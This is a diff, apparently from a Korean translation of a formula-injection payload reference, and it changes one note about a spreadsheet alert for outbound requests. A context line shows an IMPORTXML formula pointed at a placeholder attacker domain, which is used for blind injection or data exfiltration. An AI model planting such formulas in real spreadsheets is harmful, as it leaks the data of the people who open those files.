@@ -79,7 +79,7 @@ So one can test blind formula injection or a potential for data exfiltration wit
 =IMPORTXML("http://[ATTACKER.DOMAIN.TLD]/csv", "//a/@href")
 ```
 
-Note: an alert will warn the user a formula is trying to contact an external resource and ask for authorization.
+Note: 수식이 외부 리소스에 접근하려고 하면 사용자에게 이를 알리고 허용 여부를 묻는 경고창이 표시됩니다.
 
 ## References
 
